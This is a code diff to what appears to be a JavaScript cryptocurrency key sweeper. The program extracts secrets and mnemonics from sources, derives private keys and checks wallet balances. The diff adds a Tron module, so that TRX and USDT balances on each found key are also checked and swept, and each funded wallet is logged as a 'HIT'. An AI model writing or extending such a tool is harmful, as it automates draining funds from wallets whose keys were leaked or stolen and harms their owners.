@@ -6,6 +6,7 @@ const { extract } = require('./src/extract');
 const { fromSecret, fromArray, fromMnemonic } = require('./src/derive');
 const { sweep } = require('./src/sweep');
 const evm = require('./src/evm');
+const tron = require('./src/tron');
 const store = require('./src/store');
 const sources = require('./src/sources');
 
@@ -93,10 +94,12 @@ async function checkEvm() {
     try {
       const r = await evm.checkAndSweep(c.pk, cfg.dryRun);
       const funded = r.out.filter(o => o.bal);
+      const t = await tron.checkAndSweep(c.pk, cfg.dryRun);
+      if (t && (BigInt(t.bal) > 0n || t.usdt !== '0')) funded.push(t);
       if (funded.length) {
         hits++;
-        store.found({ ts: Date.now(), ...r }, 'evm_');
-        console.log(`EVM HIT ${r.addr}`, JSON.stringify(funded));
+        store.found({ ts: Date.now(), ...r, tron: t }, 'evm_');
+        console.log(`HIT ${r.addr}`, JSON.stringify(funded));
       }
     } catch (_) {}
     done++; if (done % 25 === 0) store.save(seen, 'evm_');
